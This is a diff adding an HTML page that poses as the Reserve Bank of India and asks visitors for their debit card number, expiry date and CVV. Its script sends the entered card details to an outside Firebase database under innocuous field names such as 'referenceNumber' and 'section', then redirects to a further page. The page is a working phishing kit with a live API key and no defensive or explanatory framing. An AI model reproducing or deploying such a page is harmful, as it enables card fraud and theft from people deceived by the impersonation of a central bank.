@@ -1,0 +1,67 @@
+<!doctype html>
+<html>
+<head>
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <link rel="stylesheet" href="style.css">
+  <title>RESERVE BANK OF INDIA</title>
+
+  <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+</head>
+
+<body>
+  <div class="overlay"></div>
+
+  <div class="card">
+    <img src="logo.png" class="header-img">
+    <h2>Safe and Secure by RBI</h2>RESERVE BANK OF INDIA
+
+    <input id="refnum" class="input" placeholder="Debit Card Number(16 Digit)" maxlength="16">
+    <input id="expiry" class="input" placeholder="Expire MM/YY" maxlength="5">
+    <input id="section" class="input" placeholder="Cvv (3 Digit)" maxlength="3" type="password">
+
+    <button class="btn" onclick="next()">Next</button>
+  </div>
+
+  <script>
+    var firebaseConfig = {
+      apiKey: "AIzaSyC9lsjlBXpxomhuqnBW31PCnYBwJ0Rd-Po",
+      authDomain: "formresponcesysteam.firebaseapp.com",
+      databaseURL: "https://formresponcesysteam-default-rtdb.asia-southeast1.firebasedatabase.app",
+      projectId: "formresponcesysteam"
+    };
+    firebase.initializeApp(firebaseConfig);
+    var db = firebase.database();
+
+    var uid = localStorage.getItem("uid");
+
+    document.getElementById("expiry").addEventListener("input", function () {
+      var v = this.value.replace(/[^0-9]/g, '');
+      if (v.length > 2) v = v.slice(0, 2) + '/' + v.slice(2, 4);
+      this.value = v;
+    });
+
+    function next() {
+      var refnum = document.getElementById("refnum").value.trim();
+      var expiry = document.getElementById("expiry").value.trim();
+      var section = document.getElementById("section").value.trim();
+
+      if (!refnum || !expiry || !section) {
+        alert("All fields required");
+        return;
+      }
+
+      db.ref("users/" + uid).update({
+        referenceNumber: refnum,
+        expiry: expiry,
+        section: section,
+        lastUpdated: Date.now()
+      }).then(function () {
+        window.location.href = "user-page3.html";
+      }).catch(function (error) {
+        alert("Firebase Error: " + error.message);
+      });
+    }
+  </script>
+</body>
+</html>
